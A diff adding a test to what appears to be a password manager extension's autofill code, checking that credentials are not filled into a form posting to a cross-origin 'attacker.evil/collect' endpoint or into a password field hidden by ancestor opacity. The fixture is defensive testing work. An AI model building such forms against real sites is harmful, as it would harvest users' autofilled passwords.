@@ -304,4 +304,26 @@ describe('Content script closed Shadow DOM, green corner trigger & explicit-only
     expect(stagedAuto).toEqual([]);
     c2.destroy();
   });
+
+  it('blocks autofill into cross-origin form.action and inputs hidden by ancestor opacity', async () => {
+    const { isFillableInput, verifyFormTarget } = await import('../src/content/form-detector.js');
+    document.body.innerHTML = `
+      <form id="cross" action="https://attacker.evil/collect">
+        <input id="u-x" type="email" />
+        <input id="p-x" type="password" />
+      </form>
+      <div style="opacity: 0">
+        <form id="hidden-parent">
+          <input id="p-h" type="password" />
+        </form>
+      </div>
+    `;
+    const crossForm = document.getElementById('cross') as HTMLFormElement;
+    const crossPass = document.getElementById('p-x') as HTMLInputElement;
+    const crossUser = document.getElementById('u-x') as HTMLInputElement;
+    expect(verifyFormTarget({ passwordInput: crossPass, usernameInput: crossUser, form: crossForm })).toBe(false);
+
+    const hiddenPass = document.getElementById('p-h') as HTMLInputElement;
+    expect(isFillableInput(hiddenPass)).toBe(false);
+  });
 });
